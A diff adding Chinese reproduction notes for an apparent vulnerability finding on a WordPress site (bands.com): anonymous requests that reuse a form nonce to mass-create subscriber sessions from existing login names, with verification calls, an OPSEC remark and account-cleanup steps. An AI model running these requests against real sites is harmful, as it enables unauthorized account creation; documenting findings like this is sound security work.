@@ -1,0 +1,7 @@
+复现要点（3 步，均在匿名会话、无 cookie 下）：
+1) GET https://bands.com/get/?offer=join → 提取 vp_get_nonce / vp_get_ts（可复用，未做一次性校验）。
+2) POST https://bands.com/get/?offer=join，body: mode=create&choice=join&email=<既有login>@<任意域>&password=<随机强口令>&display_name=&vp_website=&vp_get_nonce=..&vp_get_ts=..
+3) 读响应 Set-Cookie：wordpress_logged_in_* 内的登录名为 <既有login>+数字后缀（sumerian→sumerian1，danecollins→danecollins1，wpcomvip→wpcomvip3）；带该 cookie GET /wp-admin/profile.php（200，user_login=后缀名）或 GET /wp-json/wp/v2/users/me?context=edit（需页面 wpApiSettings.nonce）取 id/roles，恒为 subscriber。
+
+OPSEC：非接管，但「每次 303 即得一个订阅者会话」是可反复利用的批量获号面；同前缀账号会不断堆积（wpcomvip 已到 3）。
+清理：登录后 GET /account/ 取 vp_delete_account_nonce，POST /account/ 带 vp_delete_password+vp_delete_account=1 → 302 /?account_deleted=1。
